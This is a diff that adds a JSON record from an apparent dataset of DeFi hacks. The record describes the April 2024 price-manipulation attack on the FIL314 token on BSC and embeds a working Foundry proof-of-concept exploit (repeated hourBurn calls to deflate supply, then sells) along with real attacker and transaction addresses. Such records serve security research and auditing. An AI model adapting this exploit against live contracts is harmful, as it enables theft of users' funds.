@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240412_fil314",
+  "slug": "fil314_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "FIL314",
+  "attack_date": "2024-04-12",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "FIL314 - Insufficient Validation And Price Manipulation - Lost: ~14 BNB - Lost: ~14 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~14 BNB\n// Attacker : https://bscscan.com/address/0x4645863205b47a0a3344684489e8c446a437d66c\n// Attack Contract : https://bscscan.com/address/0xde521fbbbb0dbcfa57325a9896c34941f23e96a0\n// Created Attack Contract: https://bscscan.com/address/0x5C01B97299b32BaF75B4940fDaE158656C231847\n// Vulnerable Contract : https://bscscan.com/address/0xe8a290c6fc6fa6c0b79c9cfae1878d195aeb59af\n// Attack Tx : https://bscscan.com/tx/0x9f2eb13417190e5139d57821422fc99bced025f24452a8b31f7d68133c9b0a6c\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xe8a290c6fc6fa6c0b79c9cfae1878d195aeb59af#code\n\ninterface IFIL314 {\n    function getAmountOut(uint256 value, bool buy) external returns (uint256);\n    function hourBurn() external;\n    function transfer(address to, uint256 value) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n}\n\ncontract FIL314 is Test {\n    uint256 blocknumToForkFrom = 37_795_991;\n    IFIL314 FIL314 = IFIL314(0xE8A290c6Fc6Fa6C0b79C9cfaE1878d195aeb59aF);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n    }\n\n    function testExploit() public {\n        // Implement exploit code here\n        emit log_named_decimal_uint(\" Attacker BNB Balance Before exploit\", address(this).balance, 18);\n        // buy FIL314 token\n        address(FIL314).call{value: 0.05 ether}(\"\");\n        // deflate the token\n        for (uint256 i = 0; i < 6000; i++) {\n            FIL314.hourBurn();\n        }\n        for (uint256 i = 0; i < 10; i++) {\n            uint256 amount = FIL314.getAmountOut(address(FIL314).balance, true);\n            // sell the token\n            FIL314.transfer(address(FIL314), amount);\n        }\n\n        // Log balances after exploit\n        emit log_named_decimal_uint(\" Attacker BNB Balance After exploit\", address(this).balance, 18);\n    }\n\n    fallback() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/FIL314_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~14 BNB"
+  }
+}
